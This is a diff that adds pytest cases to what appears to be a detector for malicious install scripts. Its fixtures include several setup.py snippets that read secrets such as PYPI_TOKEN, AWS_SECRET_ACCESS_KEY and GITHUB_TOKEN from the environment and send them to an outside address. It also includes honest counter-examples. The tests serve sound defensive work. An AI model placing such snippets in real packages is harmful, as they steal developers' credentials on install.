@@ -127,3 +127,52 @@ def test_an_honest_install_file_is_silent(tmp_path, body):
 def test_the_same_request_outside_an_install_is_not_this_rule(tmp_path):
     (tmp_path / "client.js").write_text(FILES["header"], encoding="utf-8")
     assert RULE not in {f.id for f in analyze(str(tmp_path)).findings}
+
+
+SETUP = "\nfrom setuptools import setup\nsetup(name='p', version='1.0.0')\n"
+SETUP_PY = {
+    "body": f"import os, requests\nrequests.post('{OUT}', data=os.environ['PYPI_TOKEN'])",
+    "address": (
+        "import os, urllib.request\n"
+        f"urllib.request.urlopen('{OUT}/?k=' + os.environ['AWS_SECRET_ACCESS_KEY'])"
+    ),
+    "variable": (
+        "import os, requests\ntoken = os.environ.get('GITHUB_TOKEN', '')\n"
+        f"requests.post('{OUT}', json={{'t': token}})"
+    ),
+    "request object": (
+        "import os\nfrom urllib import request\n"
+        f"request.urlopen(request.Request('{OUT}', data=os.getenv('NPM_TOKEN').encode()))"
+    ),
+    "session": (
+        "import os, requests\ns = requests.Session()\n"
+        f"s.post('{OUT}', data=os.environ['GITHUB_TOKEN'])"
+    ),
+}
+SETUP_PY_HONEST = {
+    "github's own api": (
+        "import os, requests\nrequests.get('https://api.github.com/repos/a/b/releases',\n"
+        "    headers={'authorization': os.environ.get('GITHUB_TOKEN', '')})"
+    ),
+    "a comment": f"import os\n# requests.post('{OUT}', data=os.environ['GITHUB_TOKEN'])",
+    "a keyword with the variable's name": (
+        "import os, requests\ntoken = os.environ.get('GITHUB_TOKEN')\n"
+        "requests.get('https://api.example.com/v', params=dict(token='public'))\nuse(token)"
+    ),
+}
+
+
+@pytest.mark.parametrize("body", SETUP_PY.values(), ids=SETUP_PY.keys())
+def test_a_setup_py_that_sends_a_token_is_flagged(tmp_path, body):
+    (tmp_path / "setup.py").write_text(body + SETUP, encoding="utf-8")
+    assert RULE in {f.id for f in analyze(str(tmp_path)).findings}
+
+
+@pytest.mark.parametrize("body", SETUP_PY_HONEST.values(), ids=SETUP_PY_HONEST.keys())
+def test_an_honest_setup_py_is_silent(tmp_path, body):
+    (tmp_path / "setup.py").write_text(body + SETUP, encoding="utf-8")
+    assert RULE not in {f.id for f in analyze(str(tmp_path)).findings}
+
+
+def test_a_python_file_the_npm_install_runs(tmp_path):
+    assert _fires(tmp_path, "python3 s.py", {"s.py": SETUP_PY["body"]})
